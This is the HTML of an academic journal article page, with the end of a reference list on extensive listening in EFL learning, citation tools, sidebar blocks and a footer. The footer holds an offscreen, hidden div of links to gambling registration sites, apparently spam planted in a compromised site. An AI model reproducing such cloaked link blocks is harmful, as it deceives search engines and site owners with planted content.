+															<p>Su, Y. R., Hartono, R., Yuliasri, I., &amp; Widhiyanto. (2024). Why extensive listening matters? A glimpse into the perceived benefits of the extensive listening instructional goals designed for east Indonesian students. Journal of Asia TEFL, 21(1), 254–262. <a href="https://doi.org/10.18823/asiatefl.2024.21.1.18.254">https://doi.org/10.18823/asiatefl.2024.21.1.18.254</a> </p>
+															<p>Sutton, D., &amp; Webb, S. (2026). The effects of audiovisual input on second language learning: A meta-analysis. Studies in Second Language Acquisition, 1–25. doi:10.1017/S0272263126101612 </p>
+															<p>Wahidah, F. S., Mujiyanto, J., Rukmini, D., &amp; Rustipa, K. (2026a). Authentic spoken English on YouTube: Integrating YouTube vlogs into mobile-assisted extensive listening for EFL students. Elsya: Journal of English Language Studies, 8(1), 1–14. <a href="https://doi.org/10.31849/2w33z089">https://doi.org/10.31849/2w33z089</a> </p>
+															<p>Wahidah, F. S., Mujiyanto, J., Rukmini, D., &amp; Rustipa, K. (2026b). Listening beyond the text: Reframing extensive listening through digital audiobooks in EFL contexts. Utamax: Journal of Ultimate Research and Trends in Education, 8(1), 43–56. <a href="https://doi.org/10.31849/8emtjp12">https://doi.org/10.31849/8emtjp12</a> </p>
+															<p>Webb, S., Uchihara, T., &amp; Yanagisawa, A. (2023). How effective is second language incidental vocabulary learning? A meta-analysis. Language Teaching, 56(2), 161–180. <a href="https://doi.org/10.1017/S0261444822000507">https://doi.org/10.1017/S0261444822000507</a> </p>
+																		</div>
+				</section>
+			
+		</div><!-- .main_entry -->
+
+		<div class="entry_details">
+
+										<div class="item cover_image">
+					<div class="sub_item">
+													<a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/issue/view/56">
+								<img src="https://www.ojs.wahanapublikasi.com/public/journals/2/cover_issue_56_en_US.png" alt="">
+							</a>
+											</div>
+				</div>
+			
+										<div class="item galleys">
+					<h2 class="pkp_screen_reader">
+						Downloads
+					</h2>
+					<ul class="value galleys_links">
+													<li>
+								
+	
+													
+
+<a class="obj_galley_link pdf" href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/article/view/294/204">
+		
+	PDF
+
+	</a>
+							</li>
+											</ul>
+				</div>
+						
+						<div class="item published">
+				<section class="sub_item">
+					<h2 class="label">
+						Published
+					</h2>
+					<div class="value">
+																			<span>2026-04-08</span>
+																	</div>
+				</section>
+							</div>
+			
+						
+										<div class="item issue">
+
+											<section class="sub_item">
+							<h2 class="label">
+								Issue
+							</h2>
+							<div class="value">
+								<a class="title" href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/issue/view/56">
+									Vol. 5 No. 1 (2026): Austronesian: Journal of Language Science & Literature
+								</a>
+							</div>
+						</section>
+					
+											<section class="sub_item">
+							<h2 class="label">
+								Section
+							</h2>
+							<div class="value">
+								Articles
+							</div>
+						</section>
+					
+									</div>
+			
+						
+										<div class="item copyright">
+					<h2 class="label">
+						License
+					</h2>
+																										<p>Copyright (c) 2026 Christin Natalia Pajow, Nengah Nita Loktika</p>
+														<a rel="license" href="https://creativecommons.org/licenses/by-nc-sa/4.0/"><img alt="Creative Commons License" src="//i.creativecommons.org/l/by-nc-sa/4.0/88x31.png" /></a><p>This work is licensed under a <a rel="license" href="https://creativecommons.org/licenses/by-nc-sa/4.0/">Creative Commons Attribution-NonCommercial-ShareAlike 4.0 International License</a>.</p>
+																
+				</div>
+			
+				<div class="item citation">
+		<section class="sub_item citation_display">
+			<h2 class="label">
+				How to Cite
+			</h2>
+			<div class="value">
+				<div id="citationOutput" role="region" aria-live="polite">
+					<div class="csl-bib-body">
+  <div class="csl-entry">Extensive Listening and Viewing in EFL Learning: A Systematic Literature Review. (2026). <i>Austronesian: Journal of Language Science &amp; Literature</i>, <i>5</i>(1), 181-198. <a href="https://doi.org/10.59011/austronesian.5.1.2026.181-198">https://doi.org/10.59011/austronesian.5.1.2026.181-198</a></div>
+</div>
+				</div>
+				<div class="citation_formats">
+					<button class="citation_formats_button label" aria-controls="cslCitationFormats" aria-expanded="false" data-csl-dropdown="true">
+						More Citation Formats
+					</button>
+					<div id="cslCitationFormats" class="citation_formats_list" aria-hidden="true">
+						<ul class="citation_formats_styles">
+															<li>
+									<a
+											rel="nofollow"
+											aria-controls="citationOutput"
+											href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/citationstylelanguage/get/acm-sig-proceedings?submissionId=294&amp;publicationId=296&amp;issueId=56"
+											data-load-citation
+											data-json-href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/citationstylelanguage/get/acm-sig-proceedings?submissionId=294&amp;publicationId=296&amp;issueId=56&amp;return=json"
+									>
+										ACM
+									</a>
+								</li>
+															<li>
+									<a
+											rel="nofollow"
+											aria-controls="citationOutput"
+											href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/citationstylelanguage/get/acs-nano?submissionId=294&amp;publicationId=296&amp;issueId=56"
+											data-load-citation
+											data-json-href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/citationstylelanguage/get/acs-nano?submissionId=294&amp;publicationId=296&amp;issueId=56&amp;return=json"
+									>
+										ACS
+									</a>
+								</li>
+															<li>
+									<a
+											rel="nofollow"
+											aria-controls="citationOutput"
+											href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/citationstylelanguage/get/apa?submissionId=294&amp;publicationId=296&amp;issueId=56"
+											data-load-citation
+											data-json-href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/citationstylelanguage/get/apa?submissionId=294&amp;publicationId=296&amp;issueId=56&amp;return=json"
+									>
+										APA
+									</a>
+								</li>
+															<li>
+									<a
+											rel="nofollow"
+											aria-controls="citationOutput"
+											href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/citationstylelanguage/get/associacao-brasileira-de-normas-tecnicas?submissionId=294&amp;publicationId=296&amp;issueId=56"
+											data-load-citation
+											data-json-href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/citationstylelanguage/get/associacao-brasileira-de-normas-tecnicas?submissionId=294&amp;publicationId=296&amp;issueId=56&amp;return=json"
+									>
+										ABNT
+									</a>
+								</li>
+															<li>
+									<a
+											rel="nofollow"
+											aria-controls="citationOutput"
+											href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/citationstylelanguage/get/chicago-author-date?submissionId=294&amp;publicationId=296&amp;issueId=56"
+											data-load-citation
+											data-json-href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/citationstylelanguage/get/chicago-author-date?submissionId=294&amp;publicationId=296&amp;issueId=56&amp;return=json"
+									>
+										Chicago
+									</a>
+								</li>
+															<li>
+									<a
+											rel="nofollow"
+											aria-controls="citationOutput"
+											href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/citationstylelanguage/get/harvard-cite-them-right?submissionId=294&amp;publicationId=296&amp;issueId=56"
+											data-load-citation
+											data-json-href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/citationstylelanguage/get/harvard-cite-them-right?submissionId=294&amp;publicationId=296&amp;issueId=56&amp;return=json"
+									>
+										Harvard
+									</a>
+								</li>
+															<li>
+									<a
+											rel="nofollow"
+											aria-controls="citationOutput"
+											href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/citationstylelanguage/get/ieee?submissionId=294&amp;publicationId=296&amp;issueId=56"
+											data-load-citation
+											data-json-href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/citationstylelanguage/get/ieee?submissionId=294&amp;publicationId=296&amp;issueId=56&amp;return=json"
+									>
+										IEEE
+									</a>
+								</li>
+															<li>
+									<a
+											rel="nofollow"
+											aria-controls="citationOutput"
+											href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/citationstylelanguage/get/modern-language-association?submissionId=294&amp;publicationId=296&amp;issueId=56"
+											data-load-citation
+											data-json-href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/citationstylelanguage/get/modern-language-association?submissionId=294&amp;publicationId=296&amp;issueId=56&amp;return=json"
+									>
+										MLA
+									</a>
+								</li>
+															<li>
+									<a
+											rel="nofollow"
+											aria-controls="citationOutput"
+											href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/citationstylelanguage/get/turabian-fullnote-bibliography?submissionId=294&amp;publicationId=296&amp;issueId=56"
+											data-load-citation
+											data-json-href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/citationstylelanguage/get/turabian-fullnote-bibliography?submissionId=294&amp;publicationId=296&amp;issueId=56&amp;return=json"
+									>
+										Turabian
+									</a>
+								</li>
+															<li>
+									<a
+											rel="nofollow"
+											aria-controls="citationOutput"
+											href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/citationstylelanguage/get/vancouver?submissionId=294&amp;publicationId=296&amp;issueId=56"
+											data-load-citation
+											data-json-href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/citationstylelanguage/get/vancouver?submissionId=294&amp;publicationId=296&amp;issueId=56&amp;return=json"
+									>
+										Vancouver
+									</a>
+								</li>
+													</ul>
+													<div class="label">
+								Download Citation
+							</div>
+							<ul class="citation_formats_styles">
+																	<li>
+										<a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/citationstylelanguage/download/ris?submissionId=294&amp;publicationId=296&amp;issueId=56">
+											<span class="fa fa-download"></span>
+											Endnote/Zotero/Mendeley (RIS)
+										</a>
+									</li>
+																	<li>
+										<a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/citationstylelanguage/download/bibtex?submissionId=294&amp;publicationId=296&amp;issueId=56">
+											<span class="fa fa-download"></span>
+											BibTeX
+										</a>
+									</li>
+															</ul>
+											</div>
+				</div>
+			</div>
+		</section>
+	</div>
+
+
+		</div><!-- .entry_details -->
+	</div><!-- .row -->
+
+</article>
+
+	<div id="articlesBySameAuthorList">
+				</div>
+
+
+</div><!-- .page -->
+
+	</div><!-- pkp_structure_main -->
+
+									<div class="pkp_structure_sidebar left" role="complementary">
+				<div class="pkp_block block_custom" id="customblock-sertifikat-austro">
+	<h2 class="title pkp_screen_reader">sertifikat-austro</h2>
+	<div class="content">
+		<p style="font-size: 10pt; font-weight: bold; margin-bottom: 8px;">ACCREDITATION</p>
+<div style="font-size: 10pt; line-height: 1.2;">
+<div style="border-bottom: 1px solid #dddddd; padding: 6px 5px; text-align: left;"><img style="display: block; margin-left: 0; margin-right: auto;" src="https://www.ojs.wahanapublikasi.com/public/site/images/rika/2beff96e-1ad8-4094-b43c-8e9d2e32d8f1-001.png" alt="" width="140" height="94"></div>
+</div>
+	</div>
+</div>
+<div class="pkp_block block_custom" id="customblock-template-austro">
+	<h2 class="title pkp_screen_reader">template-austro</h2>
+	<div class="content">
+		<p style="font-size: 10pt; font-weight: bold; margin-bottom: 8px;">TEMPLATE</p>
+<div style="font-size: 10pt; line-height: 1.2;">
+<div style="border-bottom: 1px solid #dddddd; padding: 6px 5px; text-align: left;"><a href="https://docs.google.com/document/d/1rRzJemsvYOKX_bGHj-khBWD4G708VzV5/edit?usp=sharing&amp;ouid=101480938885469379529&amp;rtpof=true&amp;sd=true" target="_blank" rel="noopener"> <img style="display: block; margin-left: 0; margin-right: auto;" src="https://www.ojs.wahanapublikasi.com/public/site/images/rika/chatgpt-image-9-jun-2026-16.46.45.png" alt="" width="150" height="68"> </a></div>
+</div>
+	</div>
+</div>
+<div class="pkp_block block_custom" id="customblock-scopus-analysis-austro">
+	<h2 class="title pkp_screen_reader">scopus analysis-austro</h2>
+	<div class="content">
+		<p style="font-size: 10pt; font-weight: bold; margin-bottom: 8px;">CITATION ANALYSIS</p>
+<div style="font-size: 10pt; line-height: 1.2;">
+<div style="border-bottom: 1px solid #dddddd; padding: 6px 5px; text-align: left;"><a href="https://drive.google.com/file/d/1hNzmn6NgUJxv5THA8aNCTe-t1USHhn30/view?usp=sharing" target="_blank" rel="noopener"> <img style="display: block; margin-left: 0; margin-right: auto;" src="https://www.ojs.wahanapublikasi.com/public/site/images/rika/logo-citedness.png" alt="" width="241" height="84"> </a></div>
+</div>
+	</div>
+</div>
+<div class="pkp_block block_custom" id="customblock-about-the-journal-austro">
+	<h2 class="title pkp_screen_reader">about the journal-austro</h2>
+	<div class="content">
+		<p style="font-size: 10pt; font-weight: bold; margin-bottom: 8px;">ABOUT THE JOURNAL</p>
+<div style="font-size: 10pt; line-height: 1.2;">
+<div style="border-bottom: 1px solid #dddddd; padding: 6px 5px;"><a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/aimsandscope" target="_blank" rel="noopener">Aims &amp; Scope</a></div>
+<div style="border-bottom: 1px solid #dddddd; padding: 6px 5px;"><a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/schedule" target="_blank" rel="noopener">Publishing Schedule</a></div>
+<div style="border-bottom: 1px solid #dddddd; padding: 6px 5px;"><a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/copyright" target="_blank" rel="noopener">Copyright &amp; Licensing</a></div>
+</div>
+<p style="font-size: 10pt; font-weight: bold; margin-top: 20px; margin-bottom: 8px;">JOURNAL PRACTICE</p>
+<div style="font-size: 10pt; line-height: 1.2;">
+<div style="border-bottom: 1px solid #dddddd; padding: 6px 5px;"><a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/ethics" target="_blank" rel="noopener">Publication Ethics</a></div>
+<div style="border-bottom: 1px solid #dddddd; padding: 6px 5px;"><a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/peerreview" target="_blank" rel="noopener">Peer Review</a></div>
+<div style="border-bottom: 1px solid #dddddd; padding: 6px 5px;"><a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/openaccess" target="_blank" rel="noopener">Open Access Policy</a></div>
+<div style="border-bottom: 1px solid #dddddd; padding: 6px 5px;"><a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/gen-ai" target="_blank" rel="noopener">Generative AI Usage Policy</a></div>
+<div style="border-bottom: 1px solid #dddddd; padding: 6px 5px;"><a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/clearance" target="_blank" rel="noopener">Ethical Clearance Agreement</a></div>
+<div style="border-bottom: 1px solid #dddddd; padding: 6px 5px;"><a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/plagiarism" target="_blank" rel="noopener">Plagiarism Policy</a></div>
+</div>
+<p style="font-size: 10pt; font-weight: bold; margin-top: 20px; margin-bottom: 8px;">JOURNAL ORGANIZATION &amp; MANAGEMENT</p>
+<div style="font-size: 10pt; line-height: 1.2;">
+<div style="border-bottom: 1px solid #dddddd; padding: 6px 5px;"><a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/editorialboard" target="_blank" rel="noopener">Editorial Boards</a></div>
+<div style="border-bottom: 1px solid #dddddd; padding: 6px 5px;"><a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/management" target="_blank" rel="noopener">Ownership and management</a></div>
+<div style="border-bottom: 1px solid #dddddd; padding: 6px 5px;"><a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/contact" target="_blank" rel="noopener">Contact information</a></div>
+</div>
+<p style="font-size: 10pt; font-weight: bold; margin-top: 20px; margin-bottom: 8px;">JOURNAL BUSINESS PRACTICES POLICY</p>
+<div style="font-size: 10pt; line-height: 1.2;">
+<div style="border-bottom: 1px solid #dddddd; padding: 6px 5px;"><a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/authorfee" target="_blank" rel="noopener">Author Fees</a></div>
+<div style="border-bottom: 1px solid #dddddd; padding: 6px 5px;"><a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/businessmodel" target="_blank" rel="noopener">Business Models or Revenue</a></div>
+<div style="border-bottom: 1px solid #dddddd; padding: 6px 5px;"><a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/advertising" target="_blank" rel="noopener">Advertising Policy</a></div>
+<div style="border-bottom: 1px solid #dddddd; padding: 6px 5px;"><a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/marketing" target="_blank" rel="noopener">Direct Marketing</a></div>
+</div>
+	</div>
+</div>
+<div class="pkp_block block_custom" id="customblock-indexing-austro">
+	<h2 class="title pkp_screen_reader">indexing-austro</h2>
+	<div class="content">
+		<p style="font-size: 10pt; font-weight: bold; margin-bottom: 8px;">INDEXING &amp; ABSTRACTING</p>
+<div style="font-size: 10pt; line-height: 1.2;">
+<div style="border-bottom: 1px solid #dddddd; padding: 6px 5px; text-align: left;"><a href="https://sinta.kemdiktisaintek.go.id/journals/profile/15675" target="_blank" rel="noopener"> <img style="display: block; margin-left: 0; margin-right: auto;" src="https://www.ojs.wahanapublikasi.com/public/site/images/yogapratama/sinta.png" alt="" width="241" height="86"> </a></div>
+<div style="border-bottom: 1px solid #dddddd; padding: 6px 5px; text-align: left;"><a href="https://scholar.google.com/citations?hl=id&amp;user=00-oO3oAAAAJ&amp;view_op=list_works&amp;gmla=AJsN-F5h0GVcpaK3qRvz_U3pPFZInnXKpKjoWKecfeZ2KTi5Do3ZDjHvEJcKIDQfvq03Fx3L1v5PEs3B7uN4nl1X3yTDLBulU7Hju9KY6de-EXsV1-G5sA" target="_blank" rel="noopener"> <img style="display: block; margin-left: 0; margin-right: auto;" src="https://www.ojs.wahanapublikasi.com/public/site/images/rika/logo-google-scholar.jpg" alt="" width="241" height="83"> </a></div>
+<div style="border-bottom: 1px solid #dddddd; padding: 6px 5px; text-align: left;"><a href="https://app.dimensions.ai/discover/publication?search_mode=content&amp;and_facet_source_title=jour.1456221" target="_blank" rel="noopener"> <img style="display: block; margin-left: 0; margin-right: auto;" src="https://www.ojs.wahanapublikasi.com/public/site/images/rika/logo-dimensions.png" alt="" width="241" height="65"> </a></div>
+<div style="border-bottom: 1px solid #dddddd; padding: 6px 5px; text-align: left;"><a href="https://garuda.kemdiktisaintek.go.id/journal/view/26736" target="_blank" rel="noopener"> <img style="display: block; margin-left: 0; margin-right: auto;" src="https://www.ojs.wahanapublikasi.com/public/site/images/rika/logo-garuda-index.png" alt="" width="241" height="56"> </a></div>
+<div style="border-bottom: 1px solid #dddddd; padding: 6px 5px; text-align: left;"><a href="https://www.scilit.net/sources/135048" target="_blank" rel="noopener"> <img style="display: block; margin-left: 0; margin-right: auto;" src="https://www.ojs.wahanapublikasi.com/public/site/images/rika/logo-scilit2.png" alt="" width="241" height="103"> </a></div>
+<div style="border-bottom: 1px solid #dddddd; padding: 6px 5px; text-align: left;"><a href="https://search.crossref.org/search/works?q=Austronesian%3A+Journal+of+Language+Science+%26+Literature&amp;from_ui=yes" target="_blank" rel="noopener"> <img style="display: block; margin-left: 0; margin-right: auto;" src="https://www.ojs.wahanapublikasi.com/public/site/images/rika/crossref-logo.png" alt="" width="241" height="82"> </a></div>
+</div>
+	</div>
+</div>
+<div class="pkp_block block_custom" id="customblock-tools-austro">
+	<h2 class="title pkp_screen_reader">tools-austro</h2>
+	<div class="content">
+		<p style="font-size: 10pt; font-weight: bold; margin-bottom: 8px;">TOOLS</p>
+<div style="font-size: 10pt; line-height: 1.2;">
+<div style="border-bottom: 1px solid #dddddd; padding: 6px 5px; text-align: left;"><a href="https://www.turnitin.com/login_page.asp" target="_blank" rel="noopener"> <img style="display: block; margin-left: 0; margin-right: auto;" src="https://www.ojs.wahanapublikasi.com/public/site/images/rahmat/logo-turnitin-120px-fda7ee6d2ba991623d73f6983dbc0566.png" alt="" width="120" height="33"> </a></div>
+<div style="border-bottom: 1px solid #dddddd; padding: 6px 5px; text-align: left;"><a href="https://www.grammarly.com/signin" target="_blank" rel="noopener"> <img style="display: block; margin-left: 0; margin-right: auto;" src="https://www.ojs.wahanapublikasi.com/public/site/images/rahmat/logo-grammarly-120px-b27662c143ac2bc5e8507bdc263cd198.png" alt="" width="120" height="28"> </a></div>
+<div style="border-bottom: 1px solid #dddddd; padding: 6px 5px; text-align: left;"><img style="display: block; margin-left: 0; margin-right: auto;" src="https://www.ojs.wahanapublikasi.com/public/site/images/rahmat/logo-mendeley-120px.jpg" alt="" width="120" height="48"></div>
+</div>
+	</div>
+</div>
+<div class="pkp_block block_custom" id="customblock-stat-counter-austro">
+	<h2 class="title pkp_screen_reader">stat counter-austro</h2>
+	<div class="content">
+		<p style="font-size: 10pt; font-weight: bold; margin-bottom: 8px;">STAT COUNTER</p>
+<div style="font-size: 10pt; line-height: 1.2;">
+<div style="border-bottom: 1px solid #dddddd; padding: 6px 5px; text-align: left;"><a title="Web Analytics" href="http://statcounter.com/p12828085/summary/?guest=1" target="_blank" rel="noopener"> <img style="display: block; margin-left: 0; margin-right: auto;" src="https://c.statcounter.com/12828085/0/f0ede215/0/" alt="Web Analytics"> </a></div>
+</div>
+	</div>
+</div>
+<div class="pkp_block block_custom" id="customblock-visitor-austro">
+	<h2 class="title pkp_screen_reader">visitor-austro</h2>
+	<div class="content">
+		<p style="font-size: 10pt; font-weight: bold; margin-bottom: 8px;">VISITORS</p>
+<div style="font-size: 10pt; line-height: 1.2;">
+<div style="border-bottom: 1px solid #dddddd; padding: 6px 5px; text-align: left;"><a href="https://info.flagcounter.com/Wsnu" target="_blank" rel="noopener"> <img style="display: block; margin-left: 0; margin-right: auto;" src="https://s11.flagcounter.com/count2/Wsnu/bg_FFFFFF/txt_000000/border_CCCCCC/columns_2/maxflags_10/viewers_0/labels_0/pageviews_0/flags_0/percent_0/" alt="Flag Counter" border="0"> </a></div>
+</div>
+	</div>
+</div>
+<div class="pkp_block block_custom" id="customblock-issn-austro">
+	<h2 class="title pkp_screen_reader">issn-austro</h2>
+	<div class="content">
+		<p style="font-size: 10pt; font-weight: bold; margin-bottom: 8px;">ISSN JOURNAL</p>
+<div style="font-size: 10pt; line-height: 1.2;">
+<div style="border-bottom: 1px solid #dddddd; padding: 6px 5px;"><a href="https://portal.issn.org/resource/ISSN/2963-1548" target="_blank" rel="noopener">P-ISSN: 2963-1548</a></div>
+<div style="border-bottom: 1px solid #dddddd; padding: 6px 5px;"><a href="https://portal.issn.org/resource/ISSN/2961-9947" target="_blank" rel="noopener">E-ISSN: 2961-9947</a></div>
+</div>
+	</div>
+</div>
+<div class="pkp_block block_custom" id="customblock-publisher-address">
+	<h2 class="title pkp_screen_reader">publisher address-austro</h2>
+	<div class="content">
+		<p style="font-size: 10pt; font-weight: bold; margin-bottom: 8px;">PUBLISHER ADDRESS</p>
+<div style="font-size: 10pt; line-height: 1.4;">
+<div style="border-bottom: 1px solid #dddddd; padding: 6px 5px; text-align: left;">This journal is published by <strong>CV Wahana Publikasi</strong>.</div>
+<div style="border-bottom: 1px solid #dddddd; padding: 6px 5px; text-align: left;">Registered Number: <a href="https://drive.google.com/file/d/1mno-2XlZv-gTeX_pfb50pz9HRmDr3bkJ/view?usp=sharing" target="_blank" rel="noopener"> AHU-0032876.AH.01.14. </a></div>
+<div style="border-bottom: 1px solid #dddddd; padding: 10px 5px; text-align: left;"><a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/index" target="_blank" rel="noopener"> <img style="display: block; margin-left: 0; margin-right: auto;" src="https://www.ojs.wahanapublikasi.com/public/site/images/rahmat/3cm-logo.png" alt="CV Wahana Publikasi Logo" width="87" height="99"> </a></div>
+<div style="border-bottom: 1px solid #dddddd; padding: 6px 5px; text-align: left;"><strong>Address:</strong> Jl. Terompong, Sumerta Kelod, Denpasar Timur, Kota Denpasar, Bali 80239, Indonesia (behind the Faculty of Postgraduate Studies, Universitas Warmadewa).</div>
+</div>
+	</div>
+</div>
+
+			</div><!-- pkp_sidebar.left -->
+			</div><!-- pkp_structure_content -->
+
+<div class="pkp_structure_footer_wrapper" role="contentinfo">
+	<a id="pkp_content_footer"></a>
+
+	<div class="pkp_structure_footer">
+
+					<div class="pkp_footer_content">
+				<p><strong>Austronesian: Journal of Language Science &amp; Literature</strong></p>
+<p>ISSN: <a href="https://portal.issn.org/resource/ISSN/2961-9947">2961-9947</a> (online), <a href="https://portal.issn.org/resource/ISSN/2963-1548">2963-1548</a> (print)<br />Published by CV Wahana Publikasi registered with the Directorate General of General Legal Administration with Number: AHU-0032876.AH.01.14. Year 2022.<br /><br />Address: Jl. Terompong, Sumerta Kelod, Denpasar Timur, Kota Denpasar, Bali 80239, Indonesia (behind the Faculty of Postgraduate Studies, Universitas Warmadewa)<br />Phone: +621362941120<br />Email: <a href="mailto:austronesian.jlsl@gmail.com">austronesian.jlsl@gmail.com</a><br />Website: <a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/index">https://www.ojs.wahanapublikasi.com/index.php/austronesian</a></p>
+<p><img src="https://www.ojs.wahanapublikasi.com/public/site/images/rika/mceclip0.png" width="88" height="31" /></p>
+<p>This work is licensed under a <a href="https://creativecommons.org/licenses/by-nc-sa/4.0/">Creative Commons Attribution-NonCommercial-ShareAlike 4.0 International License.</a></p>
+<div class="mangsud" style="position: absolute; left: -9999px; top: -9999px; width: 1px; height: 1px; overflow: hidden;">
+<p><a href="https://for4d30.com/register">for4d</a></p>
+<p><a href="https://for4dprize.com/register">for4d</a></p>
+<p><a href="https://rokokbet24.com/register">rokokbet</a></p>
+<p><a href="https://rokokbet25.com/register">rokokbet</a></p>
+<p><a href="https://nana4dpg.com/register">nana4d</a></p>
+</div>
+			</div>
+		
+		<div class="pkp_brand_footer">
+			<a href="https://www.ojs.wahanapublikasi.com/index.php/austronesian/about/aboutThisPublishingSystem">
+				<img alt="More information about the publishing system, Platform and Workflow by OJS/PKP." src="https://www.ojs.wahanapublikasi.com/templates/images/ojs_brand.png">
+			</a>
+		</div>
+	</div>
+</div><!-- pkp_structure_footer_wrapper -->
+
+</div><!-- pkp_structure_page -->
+
+<script src="https://www.ojs.wahanapublikasi.com/lib/pkp/lib/vendor/components/jquery/jquery.min.js?v=3.4.0.10" type="text/javascript"></script><script src="https://www.ojs.wahanapublikasi.com/lib/pkp/lib/vendor/components/jqueryui/jquery-ui.min.js?v=3.4.0.10" type="text/javascript"></script><script src="https://www.ojs.wahanapublikasi.com/plugins/themes/default/js/lib/popper/popper.js?v=3.4.0.10" type="text/javascript"></script><script src="https://www.ojs.wahanapublikasi.com/plugins/themes/default/js/lib/bootstrap/util.js?v=3.4.0.10" type="text/javascript"></script><script src="https://www.ojs.wahanapublikasi.com/plugins/themes/default/js/lib/bootstrap/dropdown.js?v=3.4.0.10" type="text/javascript"></script><script src="https://www.ojs.wahanapublikasi.com/plugins/themes/default/js/main.js?v=3.4.0.10" type="text/javascript"></script><script src="https://www.ojs.wahanapublikasi.com/plugins/generic/citationStyleLanguage/js/articleCitation.js?v=3.4.0.10" type="text/javascript"></script>
+
+
+</body>
+</html>
